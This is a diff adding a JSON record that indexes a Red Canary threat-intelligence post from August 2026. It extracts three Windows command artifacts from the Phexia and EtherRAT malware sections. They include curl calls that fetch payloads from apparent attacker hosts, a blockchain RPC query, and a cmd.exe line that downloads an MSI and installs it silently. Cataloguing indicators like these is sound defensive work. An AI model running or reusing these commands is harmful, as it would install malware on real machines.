@@ -1,0 +1,36 @@
+{
+ "id": "2026-08-20-red-canary-intelligence-insights-august-2026",
+ "source": "red-canary",
+ "sourceName": "Red Canary",
+ "title": "Intelligence Insights: August 2026",
+ "url": "https://redcanary.com/blog/threat-intelligence/intelligence-insights-august-2026/",
+ "published": "2026-08-20",
+ "summary": "Debuts, departures, and danger on the blockchain in this month’s edition of Intelligence Insights.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl -A \"Mac OS X 10_15_7\" -fsSL gl1nto.spiintforge.ru/04jhdkq5",
+   "program": "curl.exe",
+   "section": "Phexia: Debuts in a tie for 6th"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "curl -s --max-time 15 https://polygon.drpc.org -X POST -H 'Content-Type: application/json' --data '{\"jsonrpc\":\"2.0\",\"method\":\"eth_call\",\"params\":[{\"to\":\"0xA3a603F8a454a9c905b4c579Bb72628F7C15C2A0\",\"data\":\"0x2686ecea\"},\"latest\"],\"id\":1}'.",
+   "program": "curl.exe",
+   "section": "Phexia: Debuts in a tie for 6th"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /v:on /c \"set r=%RANDOM%... && curl -s -L -o C:\\users\\[redacted]\\AppData\\Local\\!r!.msi reeemso.forwardbox.co.uk/132/ts.msi && msiexec /i ... /qn\".",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "EtherRAT: Debuts in a tie for 10th"
+  }
+ ]
+}
